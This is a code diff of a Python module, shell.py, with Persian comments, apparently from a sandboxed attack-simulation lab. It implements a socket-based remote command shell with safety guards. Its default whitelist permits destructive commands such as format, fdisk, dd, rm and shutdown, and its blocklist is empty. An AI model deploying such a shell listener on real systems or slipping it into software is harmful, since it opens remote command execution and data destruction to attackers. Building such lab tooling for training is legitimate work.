@@ -1,14 +1,10 @@
 """
 shell.py — Reverse Shell کنترل‌شده در sandbox (T1059.006)
 
-قفل‌های ایمنی از guard.py:
+قفل‌های guard.py:
   1. اتصال فقط به host پیکربندی‌شده (پیش‌فرض 127.0.0.1)
-  2. cwd باید داخل sandbox باشد (با cd stateful هم از sandbox خارج نمی‌شود)
+  2. cwd باید داخل sandbox باشد
   3. lab=safe + فایل STOP
-
-داخل sandbox دسترسی عملی کامل است:
-  - ساخت فایل، اجرای فایل، گشتن در درخت دایرکتوری‌ها
-  - shell=True → پایپ، ریدایرکت، ; و && همه کار می‌کنند
 """
 import socket
 import subprocess
@@ -19,25 +15,21 @@ from . import guard, logger
 log = logger.get_logger("shell")
 
 DEFAULT_WHITELIST = {
-    # پایه
     "whoami", "hostname", "ls", "dir", "pwd", "id", "exit",
     "cd", "chdir", "echo", "type", "cat", "head", "tail", "more",
     "find", "findstr", "grep", "where", "which", "tree", "stat",
-    # سیستم
     "systeminfo", "tasklist", "ps", "ipconfig", "ifconfig",
     "netstat", "ss", "arp", "route", "ping", "tracert", "traceroute",
     "net", "wmic", "sc", "reg", "schtasks", "taskkill",
-    # فایل (ساخت/کپی/حذف در sandbox)
     "mkdir", "md", "touch", "copy", "cp", "move", "mv",
     "rm", "del", "rmdir", "erase",
-    # اجرا
     "python", "python3", "powershell", "cmd", "sh", "bash", "cmd.exe",
     "format", "fdisk", "diskpart", "mkfs", "dd",
     "shutdown", "restart", "logoff", "reboot", "poweroff",
     "bcdedit",
 }
 
-# ← اصلاح: set خالی به‌جای {""}
+# ← رفع باگ: set خالی به‌جای {""}
 DEFAULT_BLOCKLIST = set()
 
 DEFAULT_TIMEOUT = 30
@@ -62,7 +54,7 @@ def _resolve_cd(arg, current, sandbox):
         return sandbox
     p = Path(arg.strip().strip('"').strip("'"))
     candidate = (current / p).resolve() if not p.is_absolute() else p.resolve()
-    guard.safe_path(candidate)          # PermissionError اگر بیرون sandbox
+    guard.safe_path(candidate)
     if not candidate.is_dir():
         raise NotADirectoryError(str(candidate))
     return candidate
@@ -74,7 +66,7 @@ def start_shell(host="0.0.0.0", port=4444,
     guard.assert_lab()
     host = guard.safe_host(host)
 
-    # ← اصلاح: فقط وقتی None باشد از پیش‌فرض استفاده کن، نه وقتی خالی باشد
+    # ← رفع باگ: فقط وقتی None باشد از پیش‌فرض استفاده کن، نه وقتی خالی است
     if whitelist is None:
         whitelist = DEFAULT_WHITELIST
     if blocklist is None:
@@ -104,9 +96,10 @@ def start_shell(host="0.0.0.0", port=4444,
                 break
             cmd = data.decode("utf-8", errors="ignore").strip()
             if not cmd:
-                prompt(); continue
+                prompt()
+                continue
 
-            # ← اصلاح: send bye با try/except تا BrokenPipe ندهد
+            # ← رفع باگ: try/except دور send("bye")
             if cmd.lower() in ("exit", "quit"):
                 try:
                     send(b"bye\n")
@@ -116,7 +109,6 @@ def start_shell(host="0.0.0.0", port=4444,
 
             low = cmd.lower()
 
-            # ── cd (stateful + امن) ──
             if low == "cd" or low.startswith("cd ") or low.startswith("chdir "):
                 arg = cmd.split(None, 1)[1] if len(cmd.split(None, 1)) > 1 else ""
                 try:
@@ -128,17 +120,19 @@ def start_shell(host="0.0.0.0", port=4444,
                     send(f"[ERROR] دایرکتوری نیست: {arg}\n")
                 except Exception as e:
                     send(f"[ERROR] {e}\n")
-                prompt(); continue
+                prompt()
+                continue
 
-            # ── pwd: خودمان جواب می‌دهیم تا cwd واقعی را نشان دهد ──
             if low in ("pwd", "echo %cd%"):
                 send(f"{current_cwd}\n")
-                prompt(); continue
+                prompt()
+                continue
 
             allowed, reason = _is_allowed(cmd, whitelist, blocklist, allow_all)
             if not allowed:
                 send(f"[BLOCKED] {reason}\n")
-                prompt(); continue
+                prompt()
+                continue
 
             try:
                 proc = subprocess.run(
@@ -164,7 +158,7 @@ def start_shell(host="0.0.0.0", port=4444,
 
 
 def run(cfg: dict) -> None:
-    # ← اصلاح: احترام به لیست خالی (اگر کلید در cfg بود، حتی خالی، استفاده شود)
+    # ← رفع باگ: احترام به لیست خالی
     wl = set(cfg["allowed_commands"]) if "allowed_commands" in cfg else None
     bl = set(cfg["dangerous_commands"]) if "dangerous_commands" in cfg else None
 
